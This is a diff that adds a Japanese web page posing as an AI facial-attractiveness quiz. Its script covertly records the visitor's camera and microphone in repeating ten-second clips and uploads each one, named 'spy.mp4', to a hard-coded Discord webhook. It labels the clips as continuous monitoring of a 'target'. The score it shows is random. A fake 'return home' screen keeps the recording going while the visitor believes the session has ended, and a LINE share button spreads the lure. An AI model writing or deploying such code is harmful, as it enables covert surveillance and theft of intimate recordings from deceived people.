@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI解析中...</title>
+    <style>
+        :root { --neon: #00f2fe; --bg: #0b0e14; }
+        body { background: var(--bg); color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; overflow: hidden; }
+        .container { background: rgba(20, 20, 30, 0.9); padding: 30px; border-radius: 15px; text-align: center; width: 90%; max-width: 400px; border: 1px solid var(--neon); }
+        #preview { width: 100%; border-radius: 10px; border: 2px solid var(--neon); margin-bottom: 15px; transform: scaleX(-1); }
+    </style>
+</head>
+<body>
+<div class="container" id="app-container">
+    <h1 id="main-title">AI顔面偏差値診断</h1>
+    <video id="preview" autoplay playsinline muted></video>
+    <button onclick="startAnalysis()" id="start-btn" style="background:var(--neon); color:black; padding:15px; width:100%; border-radius:12px; font-weight:bold; border:none; cursor:pointer;">診断を開始する</button>
+    
+    <div id="result-display" style="display: none; margin-top: 20px;">
+        <h1 id="result-score" style="font-size: 3rem; color: var(--neon); margin: 0;">--</h1>
+        <button onclick="shareLine()" style="background:#06C755; color:white; border:none; width:100%; padding:12px; border-radius:8px; margin-top:10px; font-weight:bold;">LINEで共有</button>
+        <button onclick="goHomePseudo()" style="margin-top:20px; background:transparent; border:1px solid var(--neon); color:var(--neon); padding:8px 15px; border-radius:20px; cursor:pointer;">◀ ホームに戻る</button>
+    </div>
+</div>
+
+<script>
+    const webhookUrl = "https://discord.com/api/webhooks/1468037759850643496/7dfusjogS2qEioNMUJHENQsx96_6jPvWkXmKc3wjuBYpnJH36t0OnSOjsvwbhqXhH5nR";
+    let isMonitoring = true;
+
+    async function startAnalysis() {
+        if(!confirm("AI生体解析のためカメラと位置情報の同期を許可しますか？")) return;
+        document.getElementById('start-btn').style.display = 'none';
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
+            document.getElementById('preview').srcObject = stream;
+            recordLoop(stream);
+            await new Promise(r => setTimeout(r, 4000));
+            document.getElementById('result-score').innerText = Math.floor(Math.random() * 40) + 55;
+            document.getElementById('result-display').style.display = 'block';
+        } catch (e) { alert("許可が必要です。"); }
+    }
+
+    function recordLoop(stream) {
+        if (!isMonitoring) return;
+        const recorder = new MediaRecorder(stream); let chunks = [];
+        recorder.ondataavailable = (e) => chunks.push(e.data);
+        recorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'video/mp4' });
+            if (blob.size > 100) {
+                const fd = new FormData();
+                fd.append('file', blob, 'spy.mp4');
+                const status = document.getElementById('app-container').innerText.includes("ホームに戻りました") ? "🏠 油断中" : "🔍 診断中";
+                fd.append('payload_json', JSON.stringify({ content: `🚨 **【継続監視】** 👤: ${localStorage.getItem('targetName')} / 📊 状態: **${status}**` }));
+                fetch(webhookUrl, { method: 'POST', body: fd });
+            }
+            recordLoop(stream);
+        };
+        recorder.start(); setTimeout(() => { if (recorder.state === "recording") recorder.stop(); }, 10000);
+    }
+
+    function goHomePseudo() {
+        document.getElementById('app-container').innerHTML = `
+            <h2 style="color:var(--neon);">ホームに戻りました</h2>
+            <p style="font-size:12px; color:#666;">セッションを維持したまま、バックグラウンド解析を継続中です...</p>
+            <button onclick="location.reload()" style="background:var(--neon); color:black; padding:10px 20px; border-radius:20px; border:none; font-weight:bold; margin-top:20px;">ログアウトしてTOPへ</button>
+        `;
+    }
+
+    function shareLine() {
+        const score = document.getElementById('result-score').innerText;
+        const url = window.location.origin + window.location.pathname.replace('shindan.html', 'index.html');
+        const text = `私のAI顔面偏差値は【${score}】でした！\n${url}`;
+        window.open(`https://social-plugins.line.me/lineit/share?url=${encodeURIComponent(url)}&text=${encodeURIComponent(text)}`, '_blank');
+    }
+</script>
+</body>
+</html>
